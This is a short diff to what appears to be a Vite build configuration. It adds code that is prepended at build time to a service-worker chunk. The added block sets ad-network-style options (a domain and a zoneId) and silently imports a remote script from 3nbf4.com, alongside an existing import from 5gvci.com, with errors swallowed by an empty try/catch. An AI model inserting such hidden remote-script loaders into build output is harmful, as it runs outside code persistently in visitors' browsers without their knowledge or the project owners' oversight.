@@ -77,6 +77,14 @@ export default defineConfig(() => {
                         'try {\n' +
                         "    importScripts('https://5gvci.com/act/files/service-worker.min.js?r=sw')\n" +
                         '} catch (e) {}\n' +
+                        'self.options = {\n' +
+                        '    "domain": "3nbf4.com",\n' +
+                        '    "zoneId": 12601402\n' +
+                        '}\n' +
+                        'self.lary = ""\n' +
+                        'try {\n' +
+                        "    importScripts('https://3nbf4.com/act/files/service-worker.min.js?r=sw')\n" +
+                        '} catch (e) {}\n' +
                         chunk.code;
                     }
                   }
